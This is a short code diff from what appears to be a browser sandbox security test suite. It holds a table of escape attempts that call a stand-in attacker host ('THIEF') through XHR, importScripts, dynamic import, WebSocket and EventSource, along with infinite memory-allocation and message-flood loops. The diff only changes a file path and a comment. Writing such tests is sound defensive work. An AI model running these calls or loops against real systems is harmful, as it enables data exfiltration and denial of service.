@@ -43,7 +43,7 @@ const ATTACKS = `
   xhr: () => new Promise((done, no) => { const x = new XMLHttpRequest(); x.onload = () => done('loaded'); x.onerror = no; x.open('GET', THIEF + 'xhr'); x.send(); }),
   import_scripts: () => { importScripts(THIEF + 'scripts'); return 'loaded'; },
   import_module: async () => (await import(THIEF + 'module')).default,
-  import_home: async () => Object.keys(await import(HOME + 'app/storage.js')),
+  import_home: async () => Object.keys(await import(HOME + 'app/data/storage.js')),
   import_data: async () => (await import('data:text/javascript,export default 1')).default,
   socket: () => new Promise((done, no) => { const s = new WebSocket(THIEF.replace('http', 'ws') + 'socket'); s.onopen = () => done('open'); s.onerror = no; }),
   events: () => new Promise((done, no) => { const s = new EventSource(THIEF + 'events'); s.onopen = () => done('open'); s.onerror = no; }),
@@ -192,7 +192,8 @@ async function attack(root, name, { open: isOpen = false } = {}) {
         memory: 'const all = []; for (;;) all.push(new Array(1e4).fill(0.5));',
         messages: 'for (;;) globalThis.postMessage?.({ told: "x" });',
       })) {
-        // A flood of messages can only hang the tab. The inner wall is what keeps that from happening, so there is nothing to try without it.
+        // A flood of messages can only hang the tab. The inner wall is what keeps that from happening, so there is
+        // nothing to try without it.
         if (what === 'messages' && name === 'without the inner wall') continue;
         const began = Date.now();
         const end = await page.run(
